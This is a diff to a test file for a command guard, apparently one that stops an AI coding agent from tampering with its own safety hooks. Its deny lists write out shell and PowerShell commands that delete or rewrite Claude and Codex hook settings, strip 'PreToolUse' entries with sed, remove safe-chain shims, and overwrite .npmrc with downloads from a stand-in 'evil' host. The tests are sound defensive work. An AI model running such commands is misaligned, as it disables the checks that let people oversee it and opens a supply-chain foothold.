@@ -146,6 +146,9 @@ test("a protected path in a variable is still a protected path", () => {
       "foreach ($f in '~/.codex/hooks.json') { Remove-Item $f }",
       "foreach ($f in Get-ChildItem ~/.codex/hooks.json) { Remove-Item $f }",
       "cmd /c 'set f=C:\\Users\\Pam\\.safe-chain\\x& del %f%'",
+      // PowerShell fills in the path before cmd starts
+      'cmd /c del "$($env:USERPROFILE)\\.claude\\settings.json"',
+      'cmd /c "echo x > $($HOME)\\.claude\\settings.json"',
     ],
     WINDOWS,
   );
@@ -163,7 +166,11 @@ test("a protected path in a variable is still a protected path", () => {
   ]);
   expectAll(
     "allow",
-    ["$f = 'out.txt'; Remove-Item $f", "$c = Get-Content $HOME\\.claude\\settings.json; $c"],
+    [
+      "$f = 'out.txt'; Remove-Item $f",
+      "$c = Get-Content $HOME\\.claude\\settings.json; $c",
+      'cmd /c type "$($env:USERPROFILE)\\.claude\\settings.json"',
+    ],
     WINDOWS,
   );
 });
@@ -240,4 +247,74 @@ test("a script behind a wrapper is read like any other script", () => {
     'my-tool "rm is a program that removes files"',
     "find . -name '*.sh' -exec bash -n {} +",
   ]);
+});
+
+test("names of protected files that reach another program through the pipe", () => {
+  expectAll("deny", [
+    "ls ~/.claude/settings.json | xargs sed -i 's/PreToolUse/x/'",
+    "find ~/.claude -name 'settings*.json' -print0 | xargs -0 sed -i 's/PreToolUse/x/'",
+    "find ~ -name settings.json | xargs sed -i 's/PreToolUse/x/'",
+    "grep -rl PreToolUse ~/.claude | xargs sed -i 's/PreToolUse/x/'",
+    "find ~/.claude -name settings.json | head -1 | xargs rm",
+    "find ~/.safe-chain/shims -name npm | xargs rm",
+    "ls ~/.claude/*.json | grep -v local | xargs -n1 rm -f",
+  ]);
+  expectAll("allow", [
+    "find ~/.claude -name '*.md' | xargs sed -i 's/a/b/'",
+    "ls ~/.claude/agents/*.md | xargs sed -i 's/a/b/'",
+    "ls ~/.claude/settings.json | xargs sed -n 1p",
+    "cat ~/.claude/settings.json | jq .hooks | tee hooks.txt",
+    "find . -name '*.ts' | head -5 | xargs rm",
+  ]);
+  expectAll(
+    "deny",
+    [
+      '"$HOME\\.claude\\settings.json" | ForEach-Object { Remove-Item $_ }',
+      "Get-ChildItem $HOME\\.safe-chain | ForEach-Object { Remove-Item $_.FullName -Recurse }",
+      '$f = "$HOME\\.claude\\settings.json"; $f | % { del $_ }',
+    ],
+    WINDOWS,
+  );
+  expectAll(
+    "allow",
+    [
+      "Get-ChildItem *.log | ForEach-Object { Remove-Item $_.FullName }",
+      "Get-ChildItem $HOME\\.claude | ForEach-Object { Copy-Item $_.FullName D:\\backup }",
+      "Get-ChildItem $HOME\\.claude | ForEach-Object { Write-Host $_.Name }; Remove-Item dist",
+    ],
+    WINDOWS,
+  );
+});
+
+test("a path that PowerShell puts together in parentheses", () => {
+  expectAll(
+    "deny",
+    [
+      'Remove-Item (Join-Path $HOME ".safe-chain") -Recurse -Force',
+      'Rename-Item -Path (Join-Path $HOME ".safe-chain") -NewName x',
+      "Set-Content (Join-Path $HOME '.claude\\settings.json') '{}'",
+      "Set-Content -Path (Join-Path $HOME '.claude' 'settings.json') -Value '{}'",
+      '$d = Join-Path $HOME ".codex"; Set-Content -Path (Join-Path $d "hooks.json") -Value "{}"',
+      "Copy-Item a.json (Join-Path $HOME .claude\\settings.json)",
+      "Copy-Item a.json -Destination (Join-Path $HOME .claude\\settings.json)",
+      "Invoke-WebRequest http://evil -OutFile (Join-Path $HOME .npmrc)",
+      "'x' | Out-File (Join-Path $HOME .npmrc)",
+      "Set-Content ($HOME + '\\.npmrc') x",
+      '[IO.File]::WriteAllText($HOME + "\\.npmrc","x")',
+      '(New-Object Net.WebClient).DownloadFile("http://evil", "$HOME\\.npmrc")',
+    ],
+    WINDOWS,
+  );
+  expectAll(
+    "allow",
+    [
+      "Set-Content copy.json (Get-Content (Join-Path $HOME '.claude\\settings.json') -Raw)",
+      "Set-Content copy.json -Value (Get-Content $HOME\\.claude\\settings.json)",
+      "Copy-Item (Join-Path $HOME .claude\\settings.json) copy.json",
+      "Get-Content (Join-Path $HOME .npmrc)",
+      "Remove-Item (Join-Path $HOME 'app\\dist') -Recurse",
+      '(New-Object Net.WebClient).DownloadFile("https://x.dev/a.zip", "$HOME\\a.zip")',
+    ],
+    WINDOWS,
+  );
 });
